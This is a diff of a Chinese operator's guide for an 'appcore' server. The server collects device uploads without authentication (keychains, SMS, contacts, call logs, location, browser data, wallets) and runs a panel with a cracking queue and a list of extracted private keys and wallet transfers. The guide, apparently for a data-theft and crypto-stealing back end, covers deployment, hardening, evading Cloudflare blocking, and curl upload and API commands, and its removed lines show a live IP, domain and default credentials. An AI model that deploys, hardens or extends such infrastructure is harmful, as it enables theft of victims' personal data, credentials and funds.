@@ -1,23 +1,56 @@
 # appcore 服务端使用说明（怎么用）
 
-> 对应部署：`docs/DEPLOY.md`（`45.77.18.13` `/opt/appcore`，systemd `appcore.service`，Flask 监听 `0.0.0.0:8080`，nginx 8443 TLS 前置）。
-> 本文所有命令均为实测可执行版本。
+> **状态（2027-01-02 更新）**：`45.77.18.13` 上的 appcore 部署**已按要求全部回滚**
+> （该主机还跑着别的项目，不占用）。本文件保留为「上线后怎么用」的说明书：
+> 新主机到手后按 §0 一条命令部署，入口/账号/接口用法与下文一致。
+> 回滚台账与回滚后回显见 `docs/DEPLOY.md` §0。
+
+---
+
+## 0. 重新部署（新机，一条命令）
+
+```bash
+# 本机（Windows）：打包 server/ 上传
+$K = "$env:USERPROFILE\.ssh\id_ed25519"
+tar -czf .slb-scratch\server_deploy.tar.gz --exclude=__pycache__ --exclude=*.pyc --exclude=mirage.db server
+scp -o BatchMode=yes -i $K .slb-scratch\server_deploy.tar.gz root@<NEW_HOST>:/tmp/
+
+# 新主机：解包 + 一键部署
+tar -xzf /tmp/server_deploy.tar.gz -C /root/
+bash /root/server/deploy/install_appcore.sh 8443 <PUBLIC_HOST> [DOMAIN]
+```
+
+`install_appcore.sh` 的约束（专为「主机上还有别的项目」设计）：
+
+1. 后端只绑 `127.0.0.1:8080`（gunicorn：1 worker × 8 线程 gthread），**公网 8080 不开放、ufw 不放 8080**；
+2. nginx 只新建 `/etc/nginx/sites-available/appcore-https.conf` 一个文件，`nginx -t` 失败立即删文件退出（不 reload）；
+3. HTTPS 端口先探测，被占用直接退出（不抢端口）；
+4. 不动既有 nginx 站点、既有 systemd unit、既有 certbot 证书；
+5. 同时写 certbot deploy hook `99-appcore-nginx-reload.sh`（只做 `systemctl reload nginx`）。
+
+部署后**第一件事**（脚本结尾也会打印）：
+
+```bash
+set -a; . /opt/appcore/.env; set +a
+/opt/appcore/venv/bin/python /opt/appcore/set_password.py admin --revoke-tokens
+# → 输出 NEW_PASSWORD=<24 位随机强口令>；旧 admin/admin123 立即失效，旧 token 全部下线
+```
 
 ---
 
 ## 1. 打开后台（浏览器）
 
 ```
-https://agg022.vip:8443/
+https://<PUBLIC_HOST>:8443/
 ```
 
-- 首选入口：走 Cloudflare（`agg022.vip` 橙云），边缘证书由 Let's Encrypt 提供 → **浏览器不告警**。
-- 备用入口：`https://45.77.18.13:8443/`（自签 IP SAN 证书 → 浏览器提示时点「高级 → 继续前往 45.77.18.13」）。
-- 明文：`http://45.77.18.13:8080/`（保留，未关）；`http://45.77.18.13/` → 301 到 `https://45.77.18.13:8443/`。
+- 有域名 + `/etc/letsencrypt/live/<DOMAIN>/` 时：`https://<DOMAIN>:8443/`（证书有效，不告警）；
+- 只有 IP：自签 IP SAN 证书 → 浏览器提示时点「高级 → 继续前往」；
+- 明文 8080 已关闭（gunicorn 只听 127.0.0.1），`http://<IP>/` 不再有 301。
 
-登录：**`admin` / `admin123`**（首次启动时 `database.py` seed 的账号，登录页底部有提示）。
-
-对应接口：`POST /api/auth/login`，body `{"username":"admin","password":"admin123"}` → `{"token":"…","user":{"id":1,"username":"admin","role":"admin","display_name":"超级管理员"}}`；后续所有 `/api/*` 带 `Authorization: Bearer <token>`。
+登录用 §0 改密后拿到的口令；接口 `POST /api/auth/login`，body `{"username":"admin","password":"<口令>"}`
+→ `{"token":"…","user":{"id":1,"username":"admin","role":"admin","display_name":"超级管理员"}}`；
+后续所有 `/api/*` 带 `Authorization: Bearer <token>`（有效期 24h，`JWT_EXPIRE`）。
 
 ---
 
@@ -30,7 +63,7 @@ https://agg022.vip:8443/
 | 破解隊列 | 待破解文件列表、「标记完成」 | `GET /api/crack-queue`、`POST /api/crack-queue/<file_id>/process` |
 | 私鑰信息 / 代幣轉賬記錄 | keychain 解出的私钥、钱包转账记录 | `GET /api/private-keys`、`GET /api/token-transfers` |
 | 系統管理 → 用戶管理 / 渠道管理 / 操作日誌 | 新增用户（admin/agent）、新增渠道（平台号+管道号）、审计日志 | `GET/POST /api/admin/users`、`GET/POST /api/admin/channels`、`GET /api/admin/audit-logs` |
-| 退出登录 | 注销 token | `POST /api/auth/logout` |
+| 退出登录 | 注销 token（撤销记录落 sqlite，重启后仍失效） | `POST /api/auth/logout` |
 
 文件下载：`GET /api/files/<file_id>/download`（带 `Authorization: Bearer <token>`）。
 
@@ -38,7 +71,7 @@ https://agg022.vip:8443/
 
 ## 3. 数据怎么进系统（设备端上传接口）
 
-`POST https://agg022.vip:8443/upload/<type>` —— **无 token 鉴权**，靠 header 识别设备。
+`POST https://<PUBLIC_HOST>:8443/upload/<type>` —— **无 token 鉴权**，靠 header 识别设备。
 
 | Header | 含义 | 例 |
 |---|---|---|
@@ -53,11 +86,8 @@ https://agg022.vip:8443/
 
 扩展名映射（`get_extension_by_type`）：`filesystem→.tar.gz`、`keychain→.xml`、`metadata→.json`、`thumbnail→.jpg`、`file→.bin`、`plist→.plist`、`database→.db`、`memo→.xml`、`private_key→.json`、`sms→.xml`、`call_log→.xml`、`contacts→.vcf`、`photo→.jpg`、`video→.mp4`、`location→.json`、`browser→.tar.gz`、`wallet→.json`。
 
-上传命令（实测返回 `status: ok`）：
-
 ```bash
-curl -s -X POST "https://agg022.vip:8443/upload/keychain" \
-  -A "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0.0.0 Safari/537.36" \
+curl -s -X POST "https://<PUBLIC_HOST>:8443/upload/keychain" \
   -H "X-OS-Version: 16.5" \
   -H "X-Bundle-ID: com.example.app" \
   -H "acquisition-id: dev-0001" \
@@ -73,52 +103,49 @@ curl -s -X POST "https://agg022.vip:8443/upload/keychain" \
 ## 4. 脚本调 API
 
 ```bash
-UA="Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0.0.0 Safari/537.36"
-
-# 拿 token
-TOKEN=$(curl -s -X POST "https://agg022.vip:8443/api/auth/login" \
-  -A "$UA" -H "Content-Type: application/json" \
-  -d '{"username":"admin","password":"admin123"}' \
+TOKEN=$(curl -s -X POST "https://<PUBLIC_HOST>:8443/api/auth/login" \
+  -H "Content-Type: application/json" \
+  -d '{"username":"admin","password":"<口令>"}' \
   | python -c "import sys,json;print(json.load(sys.stdin)['token'])")
 
-# 带 token 查
-curl -s "https://agg022.vip:8443/api/stats"   -A "$UA" -H "Authorization: Bearer $TOKEN"
-curl -s "https://agg022.vip:8443/api/devices" -A "$UA" -H "Authorization: Bearer $TOKEN"
-curl -s "https://agg022.vip:8443/api/crack-queue" -A "$UA" -H "Authorization: Bearer $TOKEN"
+curl -s "https://<PUBLIC_HOST>:8443/api/stats"   -H "Authorization: Bearer $TOKEN"
+curl -s "https://<PUBLIC_HOST>:8443/api/devices" -H "Authorization: Bearer $TOKEN"
+curl -s "https://<PUBLIC_HOST>:8443/api/crack-queue" -H "Authorization: Bearer $TOKEN"
 ```
 
-**两条前置**：
-1. **不带浏览器 UA 的脚本会被 Cloudflare 拦**：`Python-urllib/3.x` → `403 error code: 1010`（CF 浏览器指纹规则）。统一加 `-A "Mozilla/5.0 …"`；`curl` 默认 UA 实测能过，但建议也带上。
-2. **token 存内存 dict**（`auth.py` 的 `_tokens`）：服务重启即全部失效，需重登；有效期 24h（`JWT_EXPIRE` 缺省 86400）。
+前置说明（2027-01-02 加固后）：
+
+1. **token 撤销持久化**：撤销记录写 sqlite `auth_tokens` 表（存 `sha256(token)`，不存原文）。
+   登出、`--revoke-tokens` 强制下线在进程重启后**依然有效**；校验本身仍是 HMAC 签名 + exp 无状态校验。
+2. **真实客户端 IP**：`ProxyFix` 吃 nginx 的 `X-Forwarded-For` / `X-Forwarded-Proto`
+   → `audit_logs.ip` 记的是真实来源 IP（不是 127.0.0.1）；`X-Forwarded-Proto: https` 时应用层自动加 HSTS。
+3. 若再把域名挂 Cloudflare 橙云：`urllib` 默认 UA 会被 CF 拦（`403 error code: 1010`），
+   请求统一带浏览器 UA（`-A "Mozilla/5.0 …"`）；直连 IP 无此问题。
 
 ---
 
-## 5. 改默认密码（后台没有改密接口，改库）
+## 5. 改密
 
-`database.py:231-234`：`password_hash = sha256(password + "appcore_salt_2026")`。
-
-在服务器上执行：
+后台没有改密接口，用仓库自带 CLI（PBKDF2-HMAC-SHA256，20 万次迭代，随机盐）：
 
 ```bash
-/opt/appcore/venv/bin/python - <<'PY'
-import hashlib, sqlite3
-new = "换成你的强密码"
-h = hashlib.sha256((new + "appcore_salt_2026").encode()).hexdigest()
-c = sqlite3.connect("/var/lib/appcore/appcore.db")
-c.execute("UPDATE users SET password_hash=? WHERE username='admin'", (h,))
-c.commit(); c.close()
-print("password updated")
-PY
+set -a; . /opt/appcore/.env; set +a
+/opt/appcore/venv/bin/python /opt/appcore/set_password.py admin            # 生成 24 位随机口令
+/opt/appcore/venv/bin/python /opt/appcore/set_password.py admin 'My#Strong2027'
+/opt/appcore/venv/bin/python /opt/appcore/set_password.py admin --revoke-tokens   # 改密并让旧 token 全下线
 ```
 
-判读：用新密码调 `POST /api/auth/login` → `200` + token。旧 token 仍有效直到服务重启或 `/api/auth/logout`。
+判读：输出 `NEW_PASSWORD=…`；用新口令 `POST /api/auth/login` → `200` + token；
+旧口令 → `401`。旧格式 hash（`sha256(pw + "appcore_salt_2026")`）**仍可登录**，
+且登录成功后该用户 hash 自动升级为 PBKDF2（`database.needs_rehash` / `upgrade_password_hash`）。
 
 ---
 
 ## 6. 注意点
 
 1. `/upload/<type>` **无鉴权**（设计如此，给设备端用）：能访问 URL 的人都能 POST，`acquisition-id` / `X-Device-UID` 都来自请求头、可伪造。
-2. `admin/admin123` 对公网开着 —— 按 §5 改掉。
-3. `http://45.77.18.13:8080/` 明文入口保留；不需要就 `ufw delete allow 8080/tcp`。
-4. 日志：`ssh root@45.77.18.13 'tail -f /var/log/appcore/appcore_server.log'`；nginx 层 `/var/log/nginx/appcore-https.access.log`。
+2. 首次 `init_db` 若设了 `ADMIN_INIT_PASSWORD` 环境变量 → 用它做初始管理员口令；没设才回落 `admin123` 并打印警告。**上线第一件事就是 §0 的改密**。
+3. 8080 只绑 127.0.0.1，公网不可达；别再 `ufw allow 8080/tcp`。
+4. 日志：`tail -f /var/log/appcore/appcore_server.log`、`gunicorn-error.log`、`access.log`；nginx 层 `/var/log/nginx/appcore-https.access.log`。
 5. 服务启停：`systemctl restart appcore` / `systemctl status appcore --no-pager`。
+6. 上传上限：应用 `MAX_CONTENT_LENGTH`（默认 500MB）、nginx `client_max_body_size 512m`、gunicorn `timeout 300` 三处对齐。
